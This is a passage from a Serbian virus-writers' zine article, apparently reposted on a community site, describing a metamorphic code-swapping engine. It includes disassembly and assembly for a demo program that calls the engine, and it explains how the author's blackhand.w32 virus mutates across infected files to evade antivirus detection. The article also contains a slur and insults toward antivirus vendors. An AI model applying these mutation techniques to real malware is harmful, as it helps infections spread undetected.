+       0040102B  |. 83C6 04        ADD ESI,4 
+       0040102E  |. 90             NOP 
+       0040102F  |. 8907           MOV DWORD PTR DS:[EDI],EAX 
+       00401031  |. 83C7 04        ADD EDI,4 
+       00401034  |. 90             NOP 
+       00401035  |. 2BC0           SUB EAX,EAX 
+       00401037  |. 2BDB           SUB EBX,EBX 
+       00401039  |. 2BD2           SUB EDX,EDX 
+       0040103B  |. B8 00204000    MOV EAX,zine.00402000                    ;  ASCII "y0 My nIgGaZ" 
+       00401040  |. BB 0D204000    MOV EBX,zine.0040200D                    ;  ASCII "hello" 
+       00401045  |. 50             PUSH EAX 
+       00401046  |? 5E             POP ESI 
+       00401047  |. 53             PUSH EBX 
+       00401048  |? 5F             POP EDI 
+       00401049  |. 52             PUSH EDX                                 ; /Style => MB_OK|MB_APPLMODAL 
+       0040104A  |. 57             PUSH EDI                                 ; |Title => "hello" 
+       0040104B  |. 56             PUSH ESI                                 ; |Text => "y0 My nIgGaZ" 
+       0040104C  |. 52             PUSH EDX                                 ; |hOwner => NULL 
+       0040104D  |. E8 07050000    CALL <JMP.&USER32.MessageBoxA>           ; \MessageBoxA 
+       00401052  |. 85C0           TEST EAX,EAX 
+       00401054  |. 5F             POP EDI 
+       00401055  |. 5E             POP ESI 
+       00401056  |. 5D             POP EBP 
+       00401057  |. 5B             POP EBX 
+       00401058  |. 5B             POP EBX 
+       00401059  |. 5A             POP EDX 
+       0040105A  |. 59             POP ECX 
+       0040105B  |. 58             POP EAX 
+       0040105C  |. 2BF6           SUB ESI,ESI 
+       0040105E  |. 56             PUSH ESI                                 ; /ExitCode => 0 
+       0040105F  \. E8 FB040000    CALL <JMP.&KERNEL32.ExitProcess>         ; \ExitProcess 
+        
+I kao sto se da videti ceo kod je izmenjen, doduse ne nasumicno vec bas onako  
+kako sam ja hteo. A to je da se sve promeni, u blackhand.w32 sam implementirao  
+nasumicno menaje po pricnipu EIP gde se nalazi tako sto gledam poslednji byte  
+EIPa i ako je ispod 90h onda menjam, ako nije ostavljamo i tako dalje i tako dalje.  
+Nije najbolji random number generator ali radi posao u virusu. Jer jednom ubacen  
+u drugi fajl virus ce imati drugaciji EIP i onda od toga zavisi i mutacija u sledecoj  
+generaciji, kad inficirani fajl inficira drugi itd, itd... 
+        
+       Sintaksa za koriscenje MSE je sledeca: 
+       +-------------------------------------------------------+ 
+       |call   meta_swap_engine, adresa_virusa, velicina_virusa| 
+       +-------------------------------------------------------+ 
+        
+       Evo i koda koji sam vam gore prezentovao kroz disassembler: 
+<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<zine.asm>>>>>>>>>>>>>>>>>>>>>>>>>>>>>>>>>>>>>> 
+       .586 
+       .model flat,stdcall 
+       locals 
+       jumps 
+
+       extrn         MessageBoxA:proc 
+       extrn         ExitProcess:proc 
+
+       include       meta.inc 
+       include       useful.inc 
+
+       .data 
+                            mText         db     "y0 My nIgGaZ",0 
+                            mTitle        db     "hello",0 
+                            dummy         dd     ? 
+
+       .code 
+       __start: 
+                     mov    ecx, __meta_ends_here - __meta_starts_here 
+                     call   meta_swap_engine, offset __meta_starts_here, ecx 
+       __meta_starts_here:                      
+                            @pushad 
+                            mov    eax, offset dummy 
+                            mov    esi, eax 
+                            mov    edi, esi 
+                            @lodsd 
+                            @stosd 
+                            xor    eax, eax 
+                            xor    ebx, ebx 
+                            xor    edx, edx 
+                            mov    eax, offset mText 
+                            mov    ebx, offset mTitle 
+                            mov    esi, eax 
+                            mov    edi, ebx 
+                            call   MessageBoxA, edx, esi, edi, edx 
+                            or     eax, eax 
+                            @popad 
+                            xor    esi, esi 
+                            call   ExitProcess, esi 
+       __meta_ends_here: 
+
+       include              meta.asm                                           
+       end    __start            
+<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<zine.asm>>>>>>>>>>>>>>>>>>>>>>>>>>>>>>>>>>>>>> 
+        
+E sad zamislite ovo, sa gore pomenutom runtime enkripcijom :) Kako ce da boli  
+glava AVovce :) I normalno opet Sopshos i KAV luseri mozete ga duvate, a ujedno  
+i vase kompanije. 
+        
+NOD32 i F-Secure rulaju (heuristika je buducnost, potpisi su proslost) 
+I posle Evropa kaze nama Srbima, vi ste okrenuti proslosti?!?!?!  
+Ja kazem gluposti, vidite kako idemo napred sa novim tehnikama :)))  
+        
+
+<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<<< 
+
+Reference: 
+       Polymorphism and intel instruction format - http://www.vx.netlux.org/29a/29a-7/Articles/29A-7.027 
+       Metamorphism in practice                  - http://www.vx.netlux.org/29a/29a-6/29a-6.205 
+       Intel Architecture Software Developer's Manual: 
+                     Volume 2 - Instruction Set Reference 
+       VX Heavens                                - http://www.vx.netlux.org 
+                      
+Zahvalnice/Pohvalnice: 
+       ceo #ugs kanal i svima koji doprinose razvoju phearless zine-a 
+        
+Napusavanja: 
+       (ja sam ga pisao i mogu da kazem sta hocu) 
+       KASPERSKY - je jedna debilcina 
+       KAV useri - debili, koji veruju marketingu 
+       SOPSHOS (kako oni debili sa zapada, tako i ovi nasi iz Novog Sada) 
+                 - debili, krajnje retardirani, mos misliti koliko covek treba  
+                   biti glup pa kupiti ovaj software 
+       SOPHOS useri 
+                 - licno vas sazaljevam 
+Par lepih reci: 
+       NOD32          - rula 
+       NOD32 useri    - smekeri, ribe se loze na Nodovce :) 
+       F-Secure       - rula 
+       F-Secure useri - smekeri, ribe se lose na Fsekjurase :) 
+
+
+
+Share this article
+← previous
+next →
+New to Neperos ? Sign Up for free
+Let's discover also
+Guida allo swap usando la memory card senza swap magic
+Playstation 2 tutorials
+@Dreamcast • 4 years ago
+2x02 SQL RemoteDesktop
+omega
+@eZine • 1 year ago
+Pride and Prejudice: Revisiting pseudo-random index decryption
+tmp0ut
+@eZine • 1 year ago
+Tape and Tissue mod for PStwos and Swap Magic
+Playstation 2 tutorials
+@PS_2 • 7 years ago
+ThunderByte Anti-Virus DECRYPTION
+Hacking Tutorials
+@DrWatson • 6 years ago
+Using CUDA PTX for decryption
+valhalla
+@eZine • 5 months ago
+Keys to Personal Meta-Creation
+Forgotten Ages Research
+@intro23 • 1 year ago
+Meta-Level Languages in Viruses
+valhalla
+@eZine • 10 months ago
+Sacred Numbers as Symbols for the Meta-Creation Process
+Forgotten Ages Research
+@intro23 • 1 year ago
+Working With the Pentacle of Meta-Creation
+Forgotten Ages Research
+@intro23 • 1 year ago
+Recent Articles
+THE SHIP OF HEAVEN
+Immanuel Velikovsky
+@Samantha • 11 hours ago
+Hygla long weekend
+Hygla
+@Hygla • 11 hours ago
+The segestria and its executioner
+Green Sphere
+@dubert • 12 hours ago
+ON TESTING THE POLAR CONFIGURATION
+Immanuel Velikovsky
+@Samantha • 17 hours ago
+Via Manno anni 80 Cagliari
+Sardegna Ricette e varie
+@AniphaeS • 1 day ago
+THE MYTHICALLY BASED PLANETARY MODEL
+Immanuel Velikovsky
+@Samantha • 1 day ago
+ON MARS AND PESTILENCE
+Immanuel Velikovsky
+@Samantha • 1 day ago
+Hygla Greenwich Market
+Hygla
+@Hygla • 1 day ago
+Hygla Einer
+Hygla
+@Hygla • 1 day ago
+The Wide Window
+books corner
+@bluewillow • 1 day ago
+Recent Comments
+@guest
+17 Dec 2026
+ремонт коробки автомат
+@guest
+17 Dec 2026
+установка розеток, выключателей; Монтаж, ремонт или замена осветительных приборов
+@guest
+16 Dec 2026
+Варианты исполнения дивана Честер:
+@guest
+12 Dec 2026
+新成人网站 提供创新的成人娱乐内容。发现 有保障的色情中心 以获得现代化的体验。
+@guest
+11 Dec 2026
+This post creates a meaningful and positive atmosphere for discussion thanks to its clear wording and relaxed conversational style throughout.
+@SueMe
+6 Dec 2026
+Dali, my favourite painter
+Lost Civilizations (@lostcivilizations)
+6 Dec 2026
+Thank you for creating this amazing channel! I find it surprising that much of the scientific community has been slow to embrace Velikovsky's research. Thanks again!
+@AniphaeS
+4 Dec 2026
+Mi sembra circa 100-150gr
+@Adelaide
+3 Dec 2026
+Bene, Quanto yogurt per una porzione?
+@guest
+2 Dec 2026
+so iis it true the NY courts enable and incite coersion money coming from shadow parts of the goverment? i gave you evidence and a feder goverment building inciting it. what did you find?444
+a Francesco Arca production 2016 - 2026
+Terms of Service - Privacy Policy
